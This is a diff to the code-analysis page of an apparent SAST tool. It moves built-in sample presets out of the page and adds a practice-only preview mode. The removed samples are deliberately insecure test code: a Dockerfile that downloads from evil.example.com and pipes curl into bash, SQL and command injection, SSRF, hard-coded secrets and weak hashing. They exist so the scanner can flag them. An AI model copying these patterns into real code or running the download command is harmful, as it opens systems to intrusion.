@@ -95,155 +95,7 @@ function parseSerializedAuditEntries(raw?: string | null): SerializedAuditEntry[
 import { BatchAnalysisReport, SourceFilePayload } from "@/lib/sonar/batchAnalyzer";
 import { SarifExporter } from "@/lib/sonar/sarifExporter";
 
-const CODE_PRESETS = [
-  {
-    name: "Dockerfile: CIS Docker Benchmark Audit",
-    language: "dockerfile",
-    fileName: "Dockerfile",
-    code: `FROM node:latest
-ENV DATABASE_PASSWORD=super_secret_pw
-ADD https://evil.example.com/setup.sh /tmp/setup.sh
-RUN curl -sSL https://evil.example.com/install.sh | bash
-USER root
-CMD ["node", "server.js"]`,
-  },
-  {
-    name: "Vulnerable: SQL Injection & Hardcoded Secret",
-    language: "typescript",
-    fileName: "authController.ts",
-    code: `import { Request, Response } from 'express';
-import crypto from 'crypto';
-
-// Insecure hardcoded API secret
-const JWT_SECRET = "super_secret_jwt_key_123456789";
-const API_TOKEN = "AKIAIOSFODNN7EXAMPLE";
-
-export async function loginUser(req: Request, res: Response) {
-  const { username, password } = req.body;
-
-  // Potential Null/Undefined dereference without checks
-  const len = username.length;
-
-  // Critical: SQL Injection via direct concatenation
-  const query = "SELECT * FROM users WHERE username = '" + username + "' AND password = '" + password + "'";
-  const user = await db.query(query);
-
-  // Deprecated weak hash algorithm
-  const hash = crypto.createHash('md5').update(password).digest('hex');
-
-  // Insecure PRNG for security token
-  const sessionToken = Math.random().toString(36).substring(2);
-
-  return res.json({ token: sessionToken, hash });
-}`,
-  },
-  {
-    name: "Vulnerable: SSRF & Command Injection",
-    language: "typescript",
-    fileName: "webhookHandler.ts",
-    code: `import { execSync } from 'child_process';
-import axios from 'axios';
-
-// Permissive CORS with credentials
-const corsConfig = {
-  origin: "*",
-  credentials: true
-};
-
-export async function processWebhook(req: any) {
-  const destUrl = req.body.destUrl;
-
-  // Blocker: SSRF vulnerability via unvalidated URL
-  const response = await axios.get(destUrl);
-
-  // Blocker: Command Injection via shell execution
-  const cmd = \`ping -c 3 \${req.query.host}\`;
-  const output = execSync(cmd);
-
-  // Empty catch block - silently swallows failure
-  try {
-    saveLogs(output);
-  } catch (e) {}
-
-  return response.data;
-}`,
-  },
-  {
-    name: "Clean & Compliant (Quality Gate PASSED)",
-    language: "typescript",
-    fileName: "secureVault.ts",
-    code: `import crypto from 'crypto';
-
-export interface UserRecord {
-  id: string;
-  username: string;
-  role: string;
-}
-
-export class SecureVault {
-  private readonly secretKey: Buffer;
-
-  constructor(secretKeyHex: string) {
-    if (!secretKeyHex || secretKeyHex.length < 32) {
-      throw new Error("Invalid cryptographic key: minimum 256 bits required");
-    }
-    this.secretKey = Buffer.from(secretKeyHex, 'hex');
-  }
-
-  public generateSessionToken(): string {
-    // Cryptographically secure pseudorandom token
-    return crypto.randomBytes(32).toString('hex');
-  }
-
-  public async findUserById(id: string): Promise<UserRecord | null> {
-    if (!id || typeof id !== 'string') {
-      return null;
-    }
-    // Safe parameterized query binding
-    const result = await db.query(
-      'SELECT id, username, role FROM users WHERE id = $1',
-      [id]
-    );
-    return result.rows[0] ?? null;
-  }
-}`,
-  },
-];
-
-const BATCH_PRESET_FILES: SourceFilePayload[] = [
-  {
-    path: "services/auth-service/src/tokenManager.ts",
-    language: "typescript",
-    content: `import crypto from 'crypto';
-// Insecure secret key hardcoded
-const JWT_SECRET = "super_insecure_jwt_token_999";
-
-export function generateToken(user: any) {
-  // Insecure random
-  const salt = Math.random();
-  return crypto.createHash('md5').update(user.id + salt).digest('hex');
-}`,
-  },
-  {
-    path: "services/gateway-service/src/proxyHandler.ts",
-    language: "typescript",
-    content: `import axios from 'axios';
-export async function forwardTraffic(req: any) {
-  // SSRF risk: dynamic untrusted URL
-  const dest = req.query.destUrl;
-  return await axios.get(dest);
-}`,
-  },
-  {
-    path: "services/user-service/src/userRepository.ts",
-    language: "typescript",
-    content: `export async function findUser(rawId: string) {
-  // Critical SQL Injection
-  const q = "SELECT * FROM users WHERE id = '" + rawId + "'";
-  return db.query(q);
-}`,
-  },
-];
+import { CODE_PRESETS, BATCH_PRESET_FILES } from "@/lib/practiceCode";
 
 function parseTargetList(data: unknown): { id: string; name: string }[] {
   const records = data && typeof data === "object" && "targets" in data ? data.targets : data;
@@ -274,26 +126,24 @@ export default function CodeAnalysisPage() {
 function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnType<typeof useCurrentUser> }>) {
   const canOperate = isOperatorOrAdmin(sessionUser.role);
   const canAdmin = isAdminRole(sessionUser.role);
-  const [sourceCode, setSourceCode] = useState(CODE_PRESETS[0].code);
-  const [fileName, setFileName] = useState(CODE_PRESETS[0].fileName);
-  const [language, setLanguage] = useState(CODE_PRESETS[0].language);
+  const [sourceCode, setSourceCode] = useState("");
+  const [fileName, setFileName] = useState("");
+  const [language, setLanguage] = useState<string>("typescript");
   const [selectedTargetId, setSelectedTargetId] = useState<string>("");
   const [targets, setTargets] = useState<{ id: string; name: string }[]>([]);
 
   const [loading, setLoading] = useState(false);
-  const [singleResult, setSingleResult] = useState<{ report: CodeQualityReport; sourceCode: string; fileName: string; language: string; targetId: string; sha256: string } | null>(null);
+  const [singleResult, setSingleResult] = useState<{ report: CodeQualityReport; sourceCode: string; fileName: string; language: string; targetId: string; previewOnly: boolean; sha256: string } | null>(null);
   const report = singleResult && matchesAnalysisContext([singleResult.sourceCode, singleResult.fileName, singleResult.language, singleResult.targetId], [sourceCode, fileName, language, selectedTargetId]) ? singleResult.report : null;
   const [expandedIssue, setExpandedIssue] = useState<string | null>(null);
   const [filterCategory, setFilterCategory] = useState<string>("ALL");
   const [filterSeverity, setFilterSeverity] = useState<string>("ALL");
 
   // Batch state
-  const [batchProjectName, setBatchProjectName] = useState("Fintech Gateway Microservices");
-  const [batchFiles, setBatchFiles] = useState<Array<SourceFilePayload & { _uid?: string }>>(
-    BATCH_PRESET_FILES.map((f, i) => ({ ...f, _uid: `preset-${i}` }))
-  );
+  const [batchProjectName, setBatchProjectName] = useState("");
+  const [batchFiles, setBatchFiles] = useState<Array<SourceFilePayload & { _uid?: string }>>([]);
   const [batchLoading, setBatchLoading] = useState(false);
-  const [batchResult, setBatchResult] = useState<{ report: BatchAnalysisReport; files: typeof batchFiles; name: string; targetId: string; sha256: string } | null>(null);
+  const [batchResult, setBatchResult] = useState<{ report: BatchAnalysisReport; files: typeof batchFiles; name: string; targetId: string; previewOnly: boolean; sha256: string } | null>(null);
   const batchReport = batchResult && matchesAnalysisContext<unknown>([batchResult.files, batchResult.name, batchResult.targetId], [batchFiles, batchProjectName, selectedTargetId]) ? batchResult.report : null;
   const [analysisError, setAnalysisError] = useState<string | null>(null);
   const [confirmClearAllOpen, setConfirmClearAllOpen] = useState(false);
@@ -470,8 +320,8 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
         setAnalysisError(data?.error || `Batch analysis failed (HTTP ${res.status}).`);
         return;
       }
-      setBatchResult({ report: data.report, files: batchFiles, name: batchProjectName, targetId: selectedTargetId, sha256: data.evidence?.sha256 ?? "Not supplied" });
-      void fetchHistory();
+      setBatchResult({ report: data.report, files: batchFiles, name: batchProjectName, targetId: selectedTargetId, previewOnly: data.previewOnly === true, sha256: data.evidence?.sha256 ?? "Not supplied" });
+      if (!data.previewOnly) void fetchHistory();
     } catch {
       setAnalysisError("Batch analysis interrupted. A record may have been saved; refresh history before retrying.");
     } finally {
@@ -531,8 +381,8 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
         setAnalysisError(data?.error || `Code analysis failed (HTTP ${res.status}).`);
         return;
       }
-      setSingleResult({ report: data.report, sourceCode, fileName, language, targetId: selectedTargetId, sha256: data.evidence?.sha256 ?? "Not supplied" });
-      void fetchHistory();
+      setSingleResult({ report: data.report, sourceCode, fileName, language, targetId: selectedTargetId, previewOnly: data.previewOnly === true, sha256: data.evidence?.sha256 ?? "Not supplied" });
+      if (!data.previewOnly) void fetchHistory();
     } catch {
       setAnalysisError("Code analysis interrupted. A record may have been saved; refresh history before retrying.");
     } finally {
@@ -589,7 +439,7 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
 
   return (
     <div className="flex flex-col min-h-screen">
-      <TopHeader
+      <TopHeader workflow="code-analysis"
         title="Code analysis & local quality gates"
         description="Static Application Security Testing, Technical Debt, Clean Code Standards & Quality Gates"
         glossaryKey="sast"
@@ -650,10 +500,10 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
 
                 {/* Preset Selector */}
                 <div className="flex items-center gap-2 flex-wrap">
-                  <span className="text-xs text-slate-400">Load Preset:</span>
+                  <span className="text-xs text-slate-400">Practice only · choose a sample:</span>
                   {CODE_PRESETS.map((p, idx) => (
                     <button
-                      key={p.name}
+                      key={p.name} title={p.name}
                       type="button"
                       onClick={() => loadPreset(idx)}
                       className="text-[11px] px-2.5 py-1 rounded bg-navy-800 hover:bg-navy-700 text-slate-300 border border-navy-700 transition"
@@ -805,7 +655,7 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
 
                 <Button
                   onClick={handleRunAnalysis}
-                  disabled={!canOperate || loading || !sourceCode.trim()}
+                  disabled={!canOperate || loading || !sourceCode.trim() || !fileName.trim()}
                   title={!canOperate ? "OPERATOR or ADMIN role required to run SAST analysis" : undefined}
                   className="flex items-center gap-2 px-6"
                 >
@@ -827,7 +677,8 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
           {/* Report Results */}
           {report && (
             <div className="space-y-6 animate-in fade-in duration-300">
-              <p className="text-xs break-all text-slate-400">Supplied-input SHA-256: {singleResult?.sha256}. Not a repository commit or release approval.</p>
+              {singleResult?.previewOnly && <p role="status" className="rounded-lg border border-amber-400/40 p-3 text-sm text-amber-200">Practice only. This result was not saved. Replace all sample code with your own to save and export a review.</p>}
+          <p className="text-xs break-all text-slate-400">Supplied-input SHA-256: {singleResult?.sha256}. Not a repository commit or release approval.</p>
               {/* Local Quality Gate Banner */}
               <div
                 className={`p-5 rounded-xl border flex flex-col md:flex-row md:items-center justify-between gap-4 ${
@@ -1111,7 +962,8 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
                         <Button
                           size="sm"
                           variant="outline"
-                          onClick={() => handleExportSarif(report, report.fileName.replace(/\.[^/.]+$/, ""))}
+                          disabled={singleResult?.previewOnly}
+                  onClick={() => handleExportSarif(report, report.fileName.replace(/\.[^/.]+$/, ""))}
                           className="h-7 text-[11px] gap-1 px-2.5 text-slate-300 hover:text-white"
                         >
                           <Download className="w-3 h-3 text-cyan-400" />
@@ -1120,7 +972,8 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
                         <Button
                           size="sm"
                           variant="outline"
-                          onClick={() => handleExportSonarGeneric(report, report.fileName.replace(/\.[^/.]+$/, ""))}
+                          disabled={singleResult?.previewOnly}
+                  onClick={() => handleExportSonarGeneric(report, report.fileName.replace(/\.[^/.]+$/, ""))}
                           className="h-7 text-[11px] gap-1 px-2.5 text-slate-300 hover:text-white"
                         >
                           <Download className="w-3 h-3 text-brand-400" />
@@ -1242,6 +1095,7 @@ function CodeAnalysisWorkspace({ sessionUser }: Readonly<{ sessionUser: ReturnTy
           setBatchFiles={setBatchFiles}
           batchLoading={batchLoading}
           batchReport={batchReport}
+          previewOnly={batchResult?.previewOnly}
           evidenceDigest={batchResult?.sha256}
           canOperate={canOperate}
           onRunBatchAnalysis={handleRunBatchAnalysis}
@@ -1325,6 +1179,7 @@ function CodeAnalysisBatchTab({
   setBatchFiles,
   batchLoading,
   batchReport,
+  previewOnly,
   evidenceDigest,
   canOperate,
   onRunBatchAnalysis,
@@ -1340,6 +1195,7 @@ function CodeAnalysisBatchTab({
   setBatchFiles: React.Dispatch<React.SetStateAction<BatchFileEntry[]>>;
   batchLoading: boolean;
   batchReport: BatchAnalysisReport | null;
+  previewOnly?: boolean;
   evidenceDigest?: string;
   canOperate: boolean;
   onRunBatchAnalysis: () => Promise<void>;
@@ -1366,7 +1222,7 @@ function CodeAnalysisBatchTab({
                 onClick={() => setBatchFiles(BATCH_PRESET_FILES.map((f, i) => ({ ...f, _uid: `preset-${i}-${Date.now()}` })))}
                 className="min-h-[44px] sm:min-h-0 text-xs px-3 py-1.5 rounded-lg bg-navy-800 hover:bg-navy-700 text-slate-300 border border-navy-700 transition"
               >
-                Reset Microservices Preset
+                Load sample project
               </button>
               <Button
                 size="sm"
@@ -1379,7 +1235,7 @@ function CodeAnalysisBatchTab({
                       _uid: `file-${Date.now()}-${batchFiles.length}`,
                       path: `src/module_${batchFiles.length + 1}.ts`,
                       language: "typescript",
-                      content: "// New source file\nexport function example() {\n  return true;\n}",
+                      content: "",
                     },
                   ])
                 }
@@ -1506,7 +1362,7 @@ function CodeAnalysisBatchTab({
           <div className="pt-2 flex justify-end">
             <Button
               onClick={onRunBatchAnalysis}
-              disabled={!canOperate || batchLoading || batchFiles.length === 0}
+              disabled={!canOperate || batchLoading || !batchProjectName.trim() || batchFiles.length === 0 || batchFiles.some(file => !file.content.trim() || !file.path.trim())}
               title={!canOperate ? "OPERATOR or ADMIN role required for batch SAST" : undefined}
               className="flex items-center gap-2 px-6"
             >
@@ -1527,6 +1383,7 @@ function CodeAnalysisBatchTab({
 
       {batchReport && (
         <div className="space-y-6 animate-in fade-in duration-300">
+          {previewOnly && <p role="status" className="rounded-lg border border-amber-400/40 p-3 text-sm text-amber-200">Practice only. This result was not saved. Replace all sample code with your own to save and export a review.</p>}
           <p className="text-xs break-all text-slate-400">Supplied-input SHA-256: {evidenceDigest}. Not a repository commit or release approval.</p>
           <div
             className={`p-5 rounded-xl border flex flex-col md:flex-row md:items-center justify-between gap-4 ${
@@ -1642,6 +1499,7 @@ function CodeAnalysisBatchTab({
                 <Button
                   size="sm"
                   variant="outline"
+                  disabled={previewOnly}
                   onClick={() => onExportSarif(batchReport, "veydris_batch_project")}
                   className="h-7 text-[11px] gap-1 px-2.5 text-slate-300 hover:text-white"
                 >
@@ -1651,6 +1509,7 @@ function CodeAnalysisBatchTab({
                 <Button
                   size="sm"
                   variant="outline"
+                  disabled={previewOnly}
                   onClick={() => onExportSonarGeneric(batchReport, "veydris_batch_project")}
                   className="h-7 text-[11px] gap-1 px-2.5 text-slate-300 hover:text-white"
                 >
